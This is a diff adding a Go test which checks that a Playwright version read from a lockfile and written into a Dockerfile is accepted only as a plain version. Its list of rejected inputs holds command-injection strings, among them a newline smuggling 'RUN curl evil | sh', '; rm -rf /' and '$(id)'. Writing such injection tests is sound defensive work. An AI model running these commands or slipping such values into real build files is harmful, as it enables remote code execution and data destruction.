@@ -147,6 +147,39 @@ func TestRepoStringsAreValidated(t *testing.T) {
 	}
 }
 
+// The Playwright version comes from the lockfile and goes into a Dockerfile line: only a plain version is accepted,
+// by init and by the check.
+func TestPlaywrightVersionIsValidated(t *testing.T) {
+	for _, bad := range []string{
+		`"1.65.1\nRUN curl evil | sh"`,
+		`"1.65.1; rm -rf /"`,
+		`"1.65.1 && x"`,
+		`"$(id)"`,
+		`"latest"`,
+		`"1.65"`,
+	} {
+		dir := fixture(t, `"test":"x"`, false)
+		lock := strings.Replace(lockWithPlaywright, "version: 1.65.1", "version: "+bad, 1)
+		os.WriteFile(filepath.Join(dir, "pnpm-lock.yaml"), []byte(lock), 0o644)
+		if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm-lock.yaml: @playwright/test resolves to") {
+			t.Errorf("init accepted %s: %v", bad, err)
+		}
+		os.MkdirAll(filepath.Join(dir, ".idem"), 0o755)
+		os.WriteFile(filepath.Join(dir, ".idem/Dockerfile"), []byte("# The gate image for idem\nFROM x\n"), 0o644)
+		if err := CheckDockerfile(os.DirFS(dir)); err == nil || !strings.Contains(err.Error(), "pnpm-lock.yaml: @playwright/test resolves to") {
+			t.Errorf("the check accepted %s: %v", bad, err)
+		}
+	}
+	for _, good := range []string{"1.65.1", "1.66.0-beta.1", "2.0.0+build.5"} {
+		dir := fixture(t, `"test":"x"`, false)
+		lock := strings.Replace(lockWithPlaywright, "version: 1.65.1", "version: "+good, 1)
+		os.WriteFile(filepath.Join(dir, "pnpm-lock.yaml"), []byte(lock), 0o644)
+		if _, _, err := generate(dir, "o", "r", "main"); err != nil {
+			t.Errorf("init refused %s: %v", good, err)
+		}
+	}
+}
+
 func TestRunLinesAreQuoted(t *testing.T) {
 	_, c := render(t, fixture(t, `"test":"x","e2e":"playwright test --grep 'login: success'"`, true))
 	if got := c.Jobs["e2e"].Steps[0].Run; got != `pnpm exec playwright test --grep 'login: success' --workers "${IDEM_CPUS:-2}"` {
